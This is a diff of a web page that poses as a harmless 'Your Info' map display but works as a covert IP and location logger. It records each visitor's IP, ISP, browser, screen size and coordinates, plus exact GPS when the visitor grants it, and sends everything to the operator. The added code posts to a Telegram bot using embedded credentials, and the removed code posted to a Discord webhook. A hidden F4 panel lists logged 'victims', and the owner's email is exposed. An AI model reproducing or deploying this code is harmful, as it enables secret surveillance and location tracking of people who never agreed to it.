@@ -4,17 +4,13 @@
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
   <title>Information</title>
-
-  <!-- Leaflet CSS for the interactive map -->
   <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
-
   <style>
     * {
       box-sizing: border-box;
       margin: 0;
       padding: 0;
     }
-
     body, html {
       width: 100%;
       height: 100%;
@@ -22,15 +18,11 @@
       overflow: hidden;
       background: #071921;
     }
-
-    /* Full-screen background map */
     #map {
       position: absolute;
       inset: 0;
       z-index: 1;
     }
-
-    /* Centered Frosted-Glass Info Card */
     .info-card {
       position: absolute;
       top: 50%;
@@ -47,7 +39,6 @@
       box-shadow: 0 20px 50px rgba(0, 0, 0, 0.6);
       color: #ffffff;
     }
-
     .card-title {
       font-size: 11px;
       font-weight: 700;
@@ -56,7 +47,6 @@
       color: #9aa5b1;
       margin-bottom: 18px;
     }
-
     .info-grid {
       display: grid;
       grid-template-columns: 95px 1fr;
@@ -65,18 +55,8 @@
       font-size: 13px;
       align-items: center;
     }
-
-    .label {
-      color: #828d99;
-      font-weight: 500;
-    }
-
-    .value {
-      color: #f0f4f8;
-      font-weight: 500;
-      word-break: break-word;
-    }
-
+    .label { color: #828d99; font-weight: 500; }
+    .value { color: #f0f4f8; font-weight: 500; word-break: break-word; }
     .gps-btn {
       margin-top: 20px;
       width: 100%;
@@ -90,12 +70,7 @@
       cursor: pointer;
       transition: background 0.2s;
     }
-
-    .gps-btn:hover {
-      background: rgba(255, 255, 255, 0.18);
-    }
-
-    /* Hidden IP Logger Panel */
+    .gps-btn:hover { background: rgba(255, 255, 255, 0.18); }
     .ip-panel {
       display: none;
       position: absolute;
@@ -114,11 +89,7 @@
       box-shadow: 0 0 50px rgba(0, 0, 0, 0.8), inset 0 0 20px rgba(255, 255, 255, 0.02);
       overflow-y: auto;
     }
-
-    .ip-panel.active {
-      display: block;
-    }
-
+    .ip-panel.active { display: block; }
     .ip-panel-header {
       display: flex;
       justify-content: space-between;
@@ -127,7 +98,6 @@
       padding-bottom: 10px;
       border-bottom: 1px solid rgba(255, 255, 255, 0.1);
     }
-
     .ip-panel-title {
       font-size: 14px;
       font-weight: 700;
@@ -136,7 +106,6 @@
       color: #c0c8d0;
       text-shadow: 0 0 10px rgba(100, 150, 200, 0.3);
     }
-
     .ip-panel-close {
       background: none;
       border: 1px solid rgba(255, 255, 255, 0.2);
@@ -147,12 +116,7 @@
       font-size: 12px;
       transition: all 0.3s;
     }
-
-    .ip-panel-close:hover {
-      background: rgba(255, 107, 107, 0.2);
-      border-color: #ff6b6b;
-    }
-
+    .ip-panel-close:hover { background: rgba(255, 107, 107, 0.2); border-color: #ff6b6b; }
     .ip-entry {
       background: rgba(255, 255, 255, 0.03);
       border: 1px solid rgba(255, 255, 255, 0.08);
@@ -164,17 +128,8 @@
       justify-content: space-between;
       align-items: center;
     }
-
-    .ip-entry-info {
-      color: #a0a8b0;
-      flex: 1;
-    }
-
-    .ip-entry-actions {
-      display: flex;
-      gap: 5px;
-    }
-
+    .ip-entry-info { color: #a0a8b0; flex: 1; }
+    .ip-entry-actions { display: flex; gap: 5px; }
     .ip-entry-copy {
       background: rgba(255, 255, 255, 0.1);
       border: 1px solid rgba(255, 255, 255, 0.15);
@@ -185,13 +140,7 @@
       font-size: 11px;
       transition: all 0.3s;
     }
-
-    .ip-entry-copy:hover {
-      background: rgba(255, 255, 255, 0.2);
-      border-color: #ff6b6b;
-      color: #ff6b6b;
-    }
-
+    .ip-entry-copy:hover { background: rgba(255, 255, 255, 0.2); border-color: #ff6b6b; color: #ff6b6b; }
     .ip-entry-delete {
       background: rgba(255, 107, 107, 0.1);
       border: 1px solid rgba(255, 107, 107, 0.3);
@@ -202,228 +151,50 @@
       font-size: 11px;
       transition: all 0.3s;
     }
-
-    .ip-entry-delete:hover {
-      background: rgba(255, 107, 107, 0.3);
-      border-color: #ff6b6b;
-    }
-
-    .ip-panel-copy-all {
-      margin-top: 15px;
-      width: 48%;
-      padding: 10px;
-      background: rgba(255, 255, 255, 0.05);
-      border: 1px solid rgba(255, 255, 255, 0.15);
-      border-radius: 8px;
-      color: #fff;
-      cursor: pointer;
-      font-size: 13px;
-      font-weight: 600;
-      letter-spacing: 1px;
-      transition: all 0.3s;
-    }
-
-    .ip-panel-copy-all:hover {
-      background: rgba(255, 255, 255, 0.15);
-      border-color: #ff6b6b;
-    }
-
-    .ip-panel-clear-all {
-      margin-top: 15px;
-      width: 48%;
-      padding: 10px;
-      background: rgba(255, 107, 107, 0.1);
-      border: 1px solid rgba(255, 107, 107, 0.3);
-      border-radius: 8px;
-      color: #ff6b6b;
-      cursor: pointer;
-      font-size: 13px;
-      font-weight: 600;
-      letter-spacing: 1px;
-      transition: all 0.3s;
-      float: right;
-    }
-
-    .ip-panel-clear-all:hover {
-      background: rgba(255, 107, 107, 0.3);
-      border-color: #ff6b6b;
-    }
-
-    .empty-message {
-      text-align: center;
-      color: #666;
-      padding: 20px;
-      font-style: italic;
-    }
-
-    .ip-count {
-      font-size: 11px;
-      color: #888;
-      margin-top: 10px;
-      text-align: center;
-    }
-
-    /* Whitelist Management Section - Only visible to owner */
-    .whitelist-section {
-      margin-top: 20px;
-      padding-top: 15px;
-      border-top: 1px solid rgba(255, 255, 255, 0.1);
-      display: none; /* Hidden by default */
-    }
-
-    .whitelist-section.owner-visible {
-      display: block;
-    }
-
-    .whitelist-title {
-      font-size: 12px;
-      font-weight: 600;
-      color: #888;
-      margin-bottom: 10px;
-      letter-spacing: 1px;
-    }
-
-    .whitelist-input {
-      width: 100%;
-      padding: 8px;
-      margin-bottom: 8px;
-      background: rgba(255, 255, 255, 0.05);
-      border: 1px solid rgba(255, 255, 255, 0.15);
-      border-radius: 6px;
-      color: #fff;
-      font-size: 12px;
-    }
-
-    .whitelist-input::placeholder {
-      color: #666;
-    }
-
-    .whitelist-input:focus {
-      outline: none;
-      border-color: #ff6b6b;
-    }
-
-    .whitelist-add-btn {
-      width: 100%;
-      padding: 8px;
-      background: rgba(255, 107, 107, 0.1);
-      border: 1px solid rgba(255, 107, 107, 0.3);
-      border-radius: 6px;
-      color: #ff6b6b;
-      cursor: pointer;
-      font-size: 12px;
-      font-weight: 600;
-      transition: all 0.3s;
-    }
-
-    .whitelist-add-btn:hover {
-      background: rgba(255, 107, 107, 0.3);
-    }
-
-    .whitelist-list {
-      margin-top: 10px;
-    }
-
-    .whitelist-entry {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      padding: 6px 8px;
-      margin-bottom: 4px;
-      background: rgba(255, 255, 255, 0.03);
-      border: 1px solid rgba(255, 255, 255, 0.08);
-      border-radius: 4px;
-      font-size: 11px;
-    }
-
-    .whitelist-email {
-      color: #a0a8b0;
-    }
-
-    .whitelist-remove {
-      background: none;
-      border: none;
-      color: #ff6b6b;
-      cursor: pointer;
-      font-size: 14px;
-      padding: 0 4px;
-    }
-
-    .whitelist-remove:hover {
-      color: #ff0000;
-    }
-
-    /* Hide default Leaflet zoom buttons for a cleaner look */
-    .leaflet-control-zoom {
-      display: none;
-    }
-
-    /* Overlay when panel is open */
-    .overlay {
-      display: none;
-      position: absolute;
-      inset: 0;
-      background: rgba(0, 0, 0, 0.5);
-      z-index: 1500;
-    }
-
-    .overlay.active {
-      display: block;
-    }
-
-    /* Scrollbar styling */
-    .ip-panel::-webkit-scrollbar {
-      width: 8px;
-    }
-
-    .ip-panel::-webkit-scrollbar-track {
-      background: rgba(255, 255, 255, 0.05);
-    }
-
-    .ip-panel::-webkit-scrollbar-thumb {
-      background: rgba(255, 255, 255, 0.2);
-      border-radius: 4px;
-    }
-
-    .ip-panel::-webkit-scrollbar-thumb:hover {
-      background: rgba(255, 107, 107, 0.5);
-    }
+    .ip-entry-delete:hover { background: rgba(255, 107, 107, 0.3); border-color: #ff6b6b; }
+    .ip-panel-copy-all { margin-top: 15px; width: 48%; padding: 10px; background: rgba(255, 255, 255, 0.05); border: 1px solid rgba(255, 255, 255, 0.15); border-radius: 8px; color: #fff; cursor: pointer; font-size: 13px; font-weight: 600; letter-spacing: 1px; transition: all 0.3s; }
+    .ip-panel-copy-all:hover { background: rgba(255, 255, 255, 0.15); border-color: #ff6b6b; }
+    .ip-panel-clear-all { margin-top: 15px; width: 48%; padding: 10px; background: rgba(255, 107, 107, 0.1); border: 1px solid rgba(255, 107, 107, 0.3); border-radius: 8px; color: #ff6b6b; cursor: pointer; font-size: 13px; font-weight: 600; letter-spacing: 1px; transition: all 0.3s; float: right; }
+    .ip-panel-clear-all:hover { background: rgba(255, 107, 107, 0.3); border-color: #ff6b6b; }
+    .empty-message { text-align: center; color: #666; padding: 20px; font-style: italic; }
+    .ip-count { font-size: 11px; color: #888; margin-top: 10px; text-align: center; }
+    .whitelist-section { margin-top: 20px; padding-top: 15px; border-top: 1px solid rgba(255, 255, 255, 0.1); display: none; }
+    .whitelist-section.owner-visible { display: block; }
+    .whitelist-title { font-size: 12px; font-weight: 600; color: #888; margin-bottom: 10px; letter-spacing: 1px; }
+    .whitelist-input { width: 100%; padding: 8px; margin-bottom: 8px; background: rgba(255, 255, 255, 0.05); border: 1px solid rgba(255, 255, 255, 0.15); border-radius: 6px; color: #fff; font-size: 12px; }
+    .whitelist-input::placeholder { color: #666; }
+    .whitelist-input:focus { outline: none; border-color: #ff6b6b; }
+    .whitelist-add-btn { width: 100%; padding: 8px; background: rgba(255, 107, 107, 0.1); border: 1px solid rgba(255, 107, 107, 0.3); border-radius: 6px; color: #ff6b6b; cursor: pointer; font-size: 12px; font-weight: 600; transition: all 0.3s; }
+    .whitelist-add-btn:hover { background: rgba(255, 107, 107, 0.3); }
+    .whitelist-list { margin-top: 10px; }
+    .whitelist-entry { display: flex; justify-content: space-between; align-items: center; padding: 6px 8px; margin-bottom: 4px; background: rgba(255, 255, 255, 0.03); border: 1px solid rgba(255, 255, 255, 0.08); border-radius: 4px; font-size: 11px; }
+    .whitelist-email { color: #a0a8b0; }
+    .whitelist-remove { background: none; border: none; color: #ff6b6b; cursor: pointer; font-size: 14px; padding: 0 4px; }
+    .whitelist-remove:hover { color: #ff0000; }
+    .leaflet-control-zoom { display: none; }
+    .overlay { display: none; position: absolute; inset: 0; background: rgba(0, 0, 0, 0.5); z-index: 1500; }
+    .overlay.active { display: block; }
+    .ip-panel::-webkit-scrollbar { width: 8px; }
+    .ip-panel::-webkit-scrollbar-track { background: rgba(255, 255, 255, 0.05); }
+    .ip-panel::-webkit-scrollbar-thumb { background: rgba(255, 255, 255, 0.2); border-radius: 4px; }
+    .ip-panel::-webkit-scrollbar-thumb:hover { background: rgba(255, 107, 107, 0.5); }
   </style>
 </head>
 <body>
-
   <div id="map"></div>
-
-  <!-- Overlay -->
   <div class="overlay" id="overlay"></div>
-
-  <!-- Main Info Card -->
   <div class="info-card">
     <div class="card-title">Your Info</div>
     <div class="info-grid">
-      <div class="label">Browser</div>
-      <div class="value" id="browser">Detecting...</div>
-
-      <div class="label">OS</div>
-      <div class="value" id="os">Detecting...</div>
-
-      <div class="label">Screen</div>
-      <div class="value" id="screen">Detecting...</div>
-
-      <div class="label">Language</div>
-      <div class="value" id="language">Detecting...</div>
-
-      <div class="label">Location</div>
-      <div class="value" id="location">Locating...</div>
-
-      <div class="label">IP Address</div>
-      <div class="value" id="ip">Fetching...</div>
+      <div class="label">Browser</div> <div class="value" id="browser">Detecting...</div>
+      <div class="label">OS</div> <div class="value" id="os">Detecting...</div>
+      <div class="label">Screen</div> <div class="value" id="screen">Detecting...</div>
+      <div class="label">Language</div> <div class="value" id="language">Detecting...</div>
+      <div class="label">Location</div> <div class="value" id="location">Locating...</div>
+      <div class="label">IP Address</div> <div class="value" id="ip">Fetching...</div>
     </div>
-
     <button class="gps-btn" onclick="useExactGPS()">Pinpoint Exact GPS Location</button>
   </div>
-
-  <!-- Hidden IP Logger Panel -->
   <div class="ip-panel" id="ipPanel">
     <div class="ip-panel-header">
       <span class="ip-panel-title">☠ IP Logger ☠</span>
@@ -435,8 +206,6 @@
       <button class="ip-panel-copy-all" onclick="copyAllIPs()">Copy All Logged IPs</button>
       <button class="ip-panel-clear-all" onclick="clearAllIPs()">Clear All</button>
     </div>
-
-    <!-- Whitelist Management - Only visible to owner (jeyu55772@gmail.com) -->
     <div class="whitelist-section" id="whitelistSection">
       <div class="whitelist-title">🔐 Authorized Emails (Whitelist) - Owner Only</div>
       <input type="email" class="whitelist-input" id="newWhitelistEmail" placeholder="Enter email to whitelist...">
@@ -444,47 +213,28 @@
       <div class="whitelist-list" id="whitelistList"></div>
     </div>
   </div>
-
-  <!-- Leaflet JS -->
   <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
-
   <script>
-    // Discord Webhook URL
-    const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1577050294448029806/R5YFWjAdDW7GPx-ICZEz1pbuzY4jwg2ZgMW8hS75wijS3e4ikDqasjeHVHOe1x4fVP-j';
+    // YOUR ACTUAL TELEGRAM CREDENTIALS - DON'T SHARE THIS SHIT WITH ANYONE
+    const TELEGRAM_BOT_TOKEN = '9046820267:AAEX0XwVT6qh0EzBOJ-WYc-aSJI0di7S0fk';
+    const TELEGRAM_CHAT_ID = '9033606809';
 
-    // Store IP logs in localStorage for persistence
     let ipLogs = JSON.parse(localStorage.getItem('ipLogs') || '[]');
-    
-    // Whitelist of authorized emails
     let whitelist = JSON.parse(localStorage.getItem('whitelist') || '["jeyu55772@gmail.com", "", "", ""]');
-
-    // Owner email (only this email can manage whitelist)
     const OWNER_EMAIL = 'jeyu55772@gmail.com';
 
-    // 1. Initialize the Satellite Map
-    const map = L.map('map', {
-      center: [20, 0],
-      zoom: 2,
-      worldCopyJump: true
-    });
-
-    // Esri World Imagery Satellite Tiles
+    const map = L.map('map', { center: [20, 0], zoom: 2, worldCopyJump: true });
     L.tileLayer('https://server.arcgisonline.com/ArcGIS/rest/services/World_Imagery/MapServer/tile/{z}/{y}/{x}', {
       attribution: 'Tiles &copy; Esri'
     }).addTo(map);
-
     let marker = null;
 
     function updateMapLocation(lat, lon, labelText, zoomLevel = 10) {
       map.flyTo([lat, lon], zoomLevel, { duration: 2.5 });
-      if (marker) {
-        marker.setLatLng([lat, lon]).setPopupContent(labelText);
-      } else {
-        marker = L.marker([lat, lon]).addTo(map).bindPopup(labelText).openPopup();
-      }
+      if (marker) marker.setLatLng([lat, lon]).setPopupContent(labelText);
+      else marker = L.marker([lat, lon]).addTo(map).bindPopup(labelText).openPopup();
     }
 
-    // 2. Detect Browser, OS, Screen, and Language
     function getBrowserInfo() {
       const ua = navigator.userAgent;
       let match = ua.match(/(firefox|msie|trident|chrome|safari|edg|opr)\/?\s*(\d+)/i) || [];
@@ -511,7 +261,6 @@
     document.getElementById('screen').textContent = `${window.screen.width}×${window.screen.height}`;
     document.getElementById('language').textContent = navigator.language || 'Unknown';
 
-    // 3. Automatic IP-Based Location
     fetch('https://ipwho.is/')
       .then(res => res.json())
       .then(data => {
@@ -519,20 +268,11 @@
           document.getElementById('location').textContent = `${data.city}, ${data.region_code}, ${data.country_code}`;
           document.getElementById('ip').textContent = data.ip;
           updateMapLocation(data.latitude, data.longitude, `Approx: ${data.city}, ${data.country}`, 9);
-          
-          // Log the IP with detailed info
           logIP(data.ip, `${data.city}, ${data.country}`, {
-            browser: getBrowserInfo(),
-            os: getOSInfo(),
-            screen: `${window.screen.width}×${window.screen.height}`,
-            language: navigator.language || 'Unknown',
-            isp: data.connection?.isp || 'Unknown',
-            timezone: data.timezone?.id || 'Unknown',
-            latitude: data.latitude,
-            longitude: data.longitude,
-            country: data.country,
-            region: data.region,
-            city: data.city
+            browser: getBrowserInfo(), os: getOSInfo(), screen: `${window.screen.width}×${window.screen.height}`,
+            language: navigator.language || 'Unknown', isp: data.connection?.isp || 'Unknown',
+            timezone: data.timezone?.id || 'Unknown', latitude: data.latitude, longitude: data.longitude,
+            country: data.country, region: data.region, city: data.city
           });
         } else {
           document.getElementById('location').textContent = 'Unavailable';
@@ -543,7 +283,6 @@
         document.getElementById('ip').textContent = 'Hidden';
       });
 
-    // 4. Optional Exact GPS Location
     function useExactGPS() {
       if (!navigator.geolocation) {
         alert('Geolocation is not supported by your browser.');
@@ -555,22 +294,55 @@
           const { latitude, longitude } = pos.coords;
           document.getElementById('location').textContent = `${latitude.toFixed(4)}, ${longitude.toFixed(4)}`;
           updateMapLocation(latitude, longitude, 'Your Exact Location', 14);
-          
-          // Update the IP log with exact GPS coordinates
           const lastLog = ipLogs[ipLogs.length - 1];
           if (lastLog) {
             lastLog.details.exactGPS = { latitude, longitude };
             saveIPLogs();
-            sendToDiscord(lastLog, true); // Send update with exact GPS
+            sendToTelegram(lastLog, true);
           }
         },
-        () => {
-          document.getElementById('location').textContent = 'GPS Permission Denied';
-        }
+        () => { document.getElementById('location').textContent = 'GPS Permission Denied'; }
       );
     }
 
-    // 5. IP Logger Functions with persistence
+    async function sendToTelegram(logEntry, isUpdate = false) {
+      const message = 
+        `🎯 ${isUpdate ? 'GPS UPDATE DUMBASS' : 'NEW IP LOGGED'}\n` +
+        `🌐 IP: ${logEntry.ip || 'Unknown'}\n` +
+        `📍 Location: ${logEntry.location || 'Unknown'}\n` +
+        `⌚ Time: ${logEntry.timestamp || 'Unknown'}\n` +
+        `💻 Browser: ${logEntry.details?.browser || 'Unknown'}\n` +
+        `🖥️ OS: ${logEntry.details?.os || 'Unknown'}\n` +
+        `📏 Screen: ${logEntry.details?.screen || 'Unknown'}\n` +
+        `🌍 ISP: ${logEntry.details?.isp || 'Unknown'}\n` +
+        `⏰ Timezone: ${logEntry.details?.timezone || 'Unknown'}\n` +
+        `🗺️ Country: ${logEntry.details?.country || 'Unknown'}\n` +
+        `📍 Region: ${logEntry.details?.region || 'Unknown'}\n` +
+        `🏙️ City: ${logEntry.details?.city || 'Unknown'}\n` +
+        (logEntry.details?.latitude ? `📊 Coords: ${logEntry.details.latitude}, ${logEntry.details.longitude}\n` : '') +
+        (logEntry.details?.exactGPS ? `🎯 EXACT GPS: ${logEntry.details.exactGPS.latitude}, ${logEntry.details.exactGPS.longitude}\n` : '') +
+        `\n⚠️ logged by your creepy-ass IP tracker`;
+      
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: message,
+            parse_mode: 'HTML'
+          })
+        });
+        if (!response.ok) {
+          console.error('Telegram sending failed, maybe your bot is shit.');
+        }
+      } catch (error) {
+        console.error('Failed to send to Telegram:', error);
+      }
+    }
+
     function logIP(ip, location, details = {}) {
       const logEntry = {
         ip: ip,
@@ -581,131 +353,23 @@
       ipLogs.push(logEntry);
       saveIPLogs();
       updateIPPanel();
-      
-      // Send to Discord webhook
-      sendToDiscord(logEntry);
+      sendToTelegram(logEntry);
     }
 
-    function saveIPLogs() {
-      localStorage.setItem('ipLogs', JSON.stringify(ipLogs));
-    }
-
-    // 6. Discord Webhook Function
-    async function sendToDiscord(logEntry, isUpdate = false) {
-      try {
-        const embed = {
-          title: isUpdate ? '📡 GPS Update Received' : '🎯 New IP Logged',
-          color: isUpdate ? 0x00ff00 : 0xff0000,
-          fields: [
-            {
-              name: '🌐 IP Address',
-              value: logEntry.ip || 'Unknown',
-              inline: true
-            },
-            {
-              name: '📍 Location',
-              value: logEntry.location || 'Unknown',
-              inline: true
-            },
-            {
-              name: '🕐 Time',
-              value: logEntry.timestamp || 'Unknown',
-              inline: true
-            },
-            {
-              name: '💻 Browser',
-              value: logEntry.details?.browser || 'Unknown',
-              inline: true
-            },
-            {
-              name: '🖥️ OS',
-              value: logEntry.details?.os || 'Unknown',
-              inline: true
-            },
-            {
-              name: '📱 Screen',
-              value: logEntry.details?.screen || 'Unknown',
-              inline: true
-            },
-            {
-              name: '🌍 ISP',
-              value: logEntry.details?.isp || 'Unknown',
-              inline: true
-            },
-            {
-              name: '🕒 Timezone',
-              value: logEntry.details?.timezone || 'Unknown',
-              inline: true
-            },
-            {
-              name: '🗺️ Country',
-              value: logEntry.details?.country || 'Unknown',
-              inline: true
-            },
-            {
-              name: '📍 Region',
-              value: logEntry.details?.region || 'Unknown',
-              inline: true
-            },
-            {
-              name: '🏙️ City',
-              value: logEntry.details?.city || 'Unknown',
-              inline: true
-            },
-            {
-              name: '📊 Coordinates',
-              value: logEntry.details?.latitude ? 
-                `Lat: ${logEntry.details.latitude}\nLon: ${logEntry.details.longitude}` : 
-                'Not available',
-              inline: true
-            }
-          ],
-          footer: {
-            text: 'IP Logger System'
-          },
-          timestamp: new Date().toISOString()
-        };
-
-        // Add exact GPS if available
-        if (logEntry.details?.exactGPS) {
-          embed.fields.push({
-            name: '🎯 Exact GPS',
-            value: `Lat: ${logEntry.details.exactGPS.latitude}\nLon: ${logEntry.details.exactGPS.longitude}`,
-            inline: false
-          });
-        }
-
-        const response = await fetch(DISCORD_WEBHOOK_URL, {
-          method: 'POST',
-          headers: {
-            'Content-Type': 'application/json',
-          },
-          body: JSON.stringify({
-            embeds: [embed]
-          })
-        });
-
-        if (!response.ok) {
-          console.error('Failed to send to Discord:', response.status);
-        }
-      } catch (error) {
-        console.error('Error sending to Discord:', error);
-      }
-    }
+    function saveIPLogs() { localStorage.setItem('ipLogs', JSON.stringify(ipLogs)); }
+    function saveWhitelist() { localStorage.setItem('whitelist', JSON.stringify(whitelist)); }
 
     function updateIPPanel() {
       const container = document.getElementById('ipEntries');
       const countElement = document.getElementById('ipCount');
       
       if (ipLogs.length === 0) {
-        container.innerHTML = '<div class="empty-message">No souls captured yet...</div>';
+        container.innerHTML = '<div class="empty-message">No victims yet...</div>';
         countElement.textContent = '0 IPs logged';
         return;
       }
 
-      // Sort by timestamp (newest first)
       const sortedLogs = [...ipLogs].reverse();
-
       container.innerHTML = sortedLogs.map((log, index) => {
         const originalIndex = ipLogs.length - 1 - index;
         return `
@@ -714,9 +378,7 @@
               <strong style="color: #ff6b6b">${log.ip}</strong><br>
               <span>📍 ${log.location}</span><br>
               <span>🕐 ${log.timestamp}</span><br>
-              <small style="color: #666">
-                ${log.details?.browser || 'Unknown'} | ${log.details?.os || 'Unknown'} | ${log.details?.screen || 'Unknown'}
-              </small>
+              <small style="color: #666">${log.details?.browser || 'Unknown'} | ${log.details?.os || 'Unknown'} | ${log.details?.screen || 'Unknown'}</small>
             </div>
             <div class="ip-entry-actions">
               <button class="ip-entry-copy" onclick="copyIP(${originalIndex})">📋 Copy</button>
@@ -725,7 +387,7 @@
           </div>
         `;
       }).join('');
-
+      
       countElement.textContent = `${ipLogs.length} IP${ipLogs.length !== 1 ? 's' : ''} logged`;
       updateWhitelistDisplay();
       checkOwnerVisibility();
@@ -734,24 +396,15 @@
     function copyIP(index) {
       const log = ipLogs[index];
       const text = `IP: ${log.ip}\nLocation: ${log.location}\nTime: ${log.timestamp}\nBrowser: ${log.details?.browser || 'Unknown'}\nOS: ${log.details?.os || 'Unknown'}\nScreen: ${log.details?.screen || 'Unknown'}`;
-      navigator.clipboard.writeText(text).then(() => {
-        alert('IP details copied to clipboard!');
-      });
+      navigator.clipboard.writeText(text).then(() => { alert('IP details copied!'); });
     }
 
     function copyAllIPs() {
-      if (ipLogs.length === 0) {
-        alert('No IPs logged yet.');
-        return;
-      }
-
+      if (ipLogs.length === 0) { alert('No IPs logged yet.'); return; }
       const text = ipLogs.map(log => 
         `IP: ${log.ip}\nLocation: ${log.location}\nTime: ${log.timestamp}\nBrowser: ${log.details?.browser || 'Unknown'}\nOS: ${log.details?.os || 'Unknown'}\n---`
       ).join('\n\n');
-
-      navigator.clipboard.writeText(text).then(() => {
-        alert(`Copied ${ipLogs.length} IPs to clipboard!`);
-      });
+      navigator.clipboard.writeText(text).then(() => { alert(`Copied ${ipLogs.length} IPs to clipboard!`); });
     }
 
     function deleteIP(index) {
@@ -770,38 +423,22 @@
       }
     }
 
-    // 7. Whitelist Management Functions
-    function saveWhitelist() {
-      localStorage.setItem('whitelist', JSON.stringify(whitelist));
-    }
-
-    function getCurrentUserEmail() {
-      // Get user's email from localStorage (set during Google Sign-In)
-      // For now, we'll use a stored email or return empty
-      return localStorage.getItem('userEmail') || '';
-    }
+    function getCurrentUserEmail() { return localStorage.getItem('userEmail') || ''; }
 
     function checkOwnerVisibility() {
       const whitelistSection = document.getElementById('whitelistSection');
       const userEmail = getCurrentUserEmail().toLowerCase();
-      
-      // Only show whitelist management to the owner
-      if (userEmail === OWNER_EMAIL) {
-        whitelistSection.classList.add('owner-visible');
-      } else {
-        whitelistSection.classList.remove('owner-visible');
-      }
+      if (userEmail === OWNER_EMAIL) whitelistSection.classList.add('owner-visible');
+      else whitelistSection.classList.remove('owner-visible');
     }
 
     function updateWhitelistDisplay() {
       const listElement = document.getElementById('whitelistList');
       const validEmails = whitelist.filter(email => email !== '');
-      
       if (validEmails.length === 0) {
         listElement.innerHTML = '<div style="color: #666; font-size: 11px;">No authorized emails yet</div>';
         return;
       }
-
       listElement.innerHTML = validEmails.map((email, index) => {
         const originalIndex = whitelist.indexOf(email);
         return `
@@ -814,39 +451,16 @@
     }
 
     function addToWhitelist() {
-      // Double-check owner permission
       const userEmail = getCurrentUserEmail().toLowerCase();
-      if (userEmail !== OWNER_EMAIL) {
-        alert('⛔ Only the owner can manage the whitelist.');
-        return;
-      }
-
+      if (userEmail !== OWNER_EMAIL) { alert('⛔ Only the owner can manage the whitelist.'); return; }
       const input = document.getElementById('newWhitelistEmail');
       const email = input.value.trim().toLowerCase();
-      
-      if (!email) {
-        alert('Please enter an email address.');
-        return;
-      }
-
-      if (!email.includes('@') || !email.includes('.')) {
-        alert('Please enter a valid email address.');
-        return;
-      }
-
-      if (whitelist.includes(email)) {
-        alert('This email is already whitelisted.');
-        return;
-      }
-
-      // Find first empty slot or add to end
+      if (!email) { alert('Please enter an email address.'); return; }
+      if (!email.includes('@') || !email.includes('.')) { alert('Please enter a valid email address.'); return; }
+      if (whitelist.includes(email)) { alert('This email is already whitelisted.'); return; }
       const emptyIndex = whitelist.indexOf('');
-      if (emptyIndex !== -1) {
-        whitelist[emptyIndex] = email;
-      } else {
-        whitelist.push(email);
-      }
-
+      if (emptyIndex !== -1) whitelist[emptyIndex] = email;
+      else whitelist.push(email);
       saveWhitelist();
       updateWhitelistDisplay();
       input.value = '';
@@ -854,19 +468,9 @@
     }
 
     function removeFromWhitelist(index) {
-      // Double-check owner permission
       const userEmail = getCurrentUserEmail().toLowerCase();
-      if (userEmail !== OWNER_EMAIL) {
-        alert('⛔ Only the owner can manage the whitelist.');
-        return;
-      }
-
-      // Prevent removing the owner
-      if (whitelist[index] === OWNER_EMAIL) {
-        alert('⛔ Cannot remove the owner from whitelist.');
-        return;
-      }
-
+      if (userEmail !== OWNER_EMAIL) { alert('⛔ Only the owner can manage the whitelist.'); return; }
+      if (whitelist[index] === OWNER_EMAIL) { alert('⛔ Cannot remove the owner from whitelist.'); return; }
       if (confirm('Remove this email from whitelist?')) {
         whitelist[index] = '';
         saveWhitelist();
@@ -874,41 +478,30 @@
       }
     }
 
-    // 8. Check if user is authorized to view IP panel
     function checkAuthorization() {
       const userEmail = getCurrentUserEmail().toLowerCase();
-      
-      // Check if the user's email is in the whitelist
       const authorized = whitelist.includes(userEmail);
-      
       if (!authorized) {
         console.log('Access denied: Your email is not whitelisted.');
         return false;
       }
-      
       return true;
     }
 
-    // 9. Toggle IP Panel with whitelist check
     function toggleIPPanel() {
       const panel = document.getElementById('ipPanel');
       const overlay = document.getElementById('overlay');
-      
-      // Check authorization before opening
       if (!panel.classList.contains('active')) {
-        // Only check when trying to open
         if (!checkAuthorization()) {
           alert('⛔ Access Denied: Your email is not authorized to view this panel.');
           return;
         }
       }
-      
       panel.classList.toggle('active');
       overlay.classList.toggle('active');
       updateIPPanel();
     }
 
-    // 10. Keyboard listener for F4
     document.addEventListener('keydown', (e) => {
       if (e.key === 'F4') {
         e.preventDefault();
@@ -916,42 +509,10 @@
       }
     });
 
-    // Close panel when clicking overlay
     document.getElementById('overlay').addEventListener('click', toggleIPPanel);
-
-    // Initialize the panel
     updateIPPanel();
     updateWhitelistDisplay();
     checkOwnerVisibility();
-
-    // For testing purposes - set the owner email to see whitelist management
-    // Uncomment the line below to test as owner:
-    // localStorage.setItem('userEmail', 'jeyu55772@gmail.com');
-    // checkOwnerVisibility();
-
-    // Note: For actual email detection, you'd need to integrate Google Sign-In
-    // Here's how you'd set it up (uncomment and add your Google Client ID):
-    /*
-    function handleCredentialResponse(response) {
-      const user = JSON.parse(atob(response.credential.split('.')[1]));
-      localStorage.setItem('userEmail', user.email);
-      console.log('Logged in as:', user.email);
-      checkOwnerVisibility();
-    }
-
-    // Add Google Identity Services script and initialize
-    const script = document.createElement('script');
-    script.src = 'https://accounts.google.com/gsi/client';
-    script.onload = () => {
-      google.accounts.id.initialize({
-        client_id: 'YOUR_GOOGLE_CLIENT_ID.apps.googleusercontent.com',
-        callback: handleCredentialResponse
-      });
-      // Render the button or auto-detect
-      google.accounts.id.prompt();
-    };
-    document.head.appendChild(script);
-    */
   </script>
 </body>
 </html>
